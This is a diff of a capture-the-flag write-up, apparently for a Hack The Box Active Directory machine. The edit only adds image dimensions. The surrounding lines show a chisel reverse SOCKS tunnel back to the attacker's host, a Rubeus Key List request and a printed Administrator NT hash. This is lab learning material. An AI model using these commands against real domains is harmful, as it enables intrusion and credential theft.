@@ -121,11 +121,11 @@ There are no AS-REP roastable or Kerberoastable accounts, so this isn't a cracki
 
 I collected with `bloodhound-python -c All` and loaded it into BloodHound CE. j.arbuckle has nothing useful beyond IT Support membership. l.wilson is more interesting. It's in Remote Management Users and has ForceChangePassword over l.wilson_adm:
 
-<img src="media/bh-lwilson.webp" alt="BloodHound: L.WILSON has ForceChangePassword over L.WILSON_ADM, and is a member of Remote Management Users and Remote Desktop Users" loading="lazy">
+<img width="736" height="654" src="media/bh-lwilson.webp" alt="BloodHound: L.WILSON has ForceChangePassword over L.WILSON_ADM, and is a member of Remote Management Users and Remote Desktop Users" loading="lazy">
 
 l.wilson_adm is the only member of Tier 1, and Tier 1 can add itself to RODC Administrators:
 
-<img src="media/bh-addself.webp" alt="BloodHound: L.WILSON_ADM is a member of TIER 1, which has AddSelf on RODC ADMINISTRATORS" loading="lazy">
+<img width="707" height="213" src="media/bh-addself.webp" alt="BloodHound: L.WILSON_ADM is a member of TIER 1, which has AddSelf on RODC ADMINISTRATORS" loading="lazy">
 
 So once I'm l.wilson, the rest of the path is laid out. The question is how j.arbuckle gets to l.wilson, and BloodHound shows no edge for it.
 
@@ -235,7 +235,7 @@ RODC01 is a VM on that switch at 192.168.100.2. I upload chisel to DC01 and run 
 *Evil-WinRM* PS C:\Users\l.wilson_adm\Documents> .\chisel.exe client 10.10.16.135:8889 R:socks
 ```
 
-<img src="media/diagram-network.webp" alt="Network: Kali reaches DC01 at 10.129.244.207; DC01 is 192.168.100.1 on an internal Hyper-V switch; RODC01 is 192.168.100.2, reached through a chisel reverse SOCKS tunnel via DC01" loading="lazy">
+<img width="1472" height="330" src="media/diagram-network.webp" alt="Network: Kali reaches DC01 at 10.129.244.207; DC01 is 192.168.100.1 on an internal Hyper-V switch; RODC01 is 192.168.100.2, reached through a chisel reverse SOCKS tunnel via DC01" loading="lazy">
 
 ### RBCD
 
@@ -330,7 +330,7 @@ PS C:\Windows\Temp> .\Rubeus.exe asktgs /keyList /service:krbtgt/garfield.htb /d
   Password Hash            :  EE238F6DEBC752010428F20875B092D5
 ```
 
-<img src="media/diagram-keylist.webp" alt="Sequence: the attacker, SYSTEM on RODC01, forges an Administrator TGT signed as RODC 8245 and sends a Key List TGS request to DC01; DC01 checks RODC01's PRP, which now allows Administrator, and returns Administrator's NT hash; the attacker then uses WinRM as Administrator" loading="lazy">
+<img width="1414" height="790" src="media/diagram-keylist.webp" alt="Sequence: the attacker, SYSTEM on RODC01, forges an Administrator TGT signed as RODC 8245 and sends a Key List TGS request to DC01; DC01 checks RODC01's PRP, which now allows Administrator, and returns Administrator's NT hash; the attacker then uses WinRM as Administrator" loading="lazy">
 
 Impacket's `secretsdump -use-keylist` should do the same from Kali, but it sends the wrong realm and fails with `KDC_ERR_WRONG_REALM`. Running Rubeus on RODC01 avoids that.
 
